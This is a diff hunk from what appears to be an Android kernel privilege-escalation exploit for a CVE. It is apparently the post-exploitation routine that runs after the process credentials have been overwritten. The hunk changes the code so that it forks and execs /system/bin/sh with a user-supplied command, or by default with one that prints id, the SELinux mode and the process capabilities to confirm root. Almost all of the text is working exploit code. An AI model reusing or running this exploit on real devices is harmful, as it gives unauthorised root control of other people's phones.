@@ -5661,19 +5661,33 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
 
         printf("[+] exec sh in place (cred == real_cred)\n");
         PLOG("exec in place eff=%#llx\n", eff);
-        oracle_shutdown();
         {
             const char *scmd = getenv("CVE99491_SHELL_CMD");
-
-            execl("/system/bin/sh", "sh", "-c",
-                  (scmd && *scmd) ? scmd :
+            const char *cmd = (scmd && *scmd) ? scmd :
                   "{ id; echo ---; getenforce; echo ---; "
                   "grep -E '^(Uid|Gid|CapInh|CapPrm|CapEff|CapBnd):' "
-                  "/proc/self/status; } 2>&1",
-                  (char *)NULL);
+                  "/proc/self/status; } 2>&1";
+            PLOG("shell cmd=%s\n", cmd);
+            pid_t sh = fork();
+            if (sh == 0) {
+                oracle_shutdown();
+                execl("/system/bin/sh", "sh", "-c", cmd, (char *)NULL);
+                fprintf(stderr, "[-] exec sh failed: %s\n", strerror(errno));
+                PLOG("exec sh failed errno=%d\n", errno);
+                _exit(127);
+            }
+            if (sh < 0) {
+                PLOG("fork shell failed errno=%d\n", errno);
+                fprintf(stderr, "[-] fork shell failed: %s\n", strerror(errno));
+            } else {
+                int st = 0;
+                waitpid(sh, &st, 0);
+                PLOG("shell cmd exit=%#x\n", st);
+                printf("[*] shell cmd exit=%#x\n", st);
+            }
         }
-        fprintf(stderr, "[-] exec sh failed: %s\n", strerror(errno));
-        _exit(2);
+        oracle_shutdown();
+        _exit(0);
         return 1;
     }
 
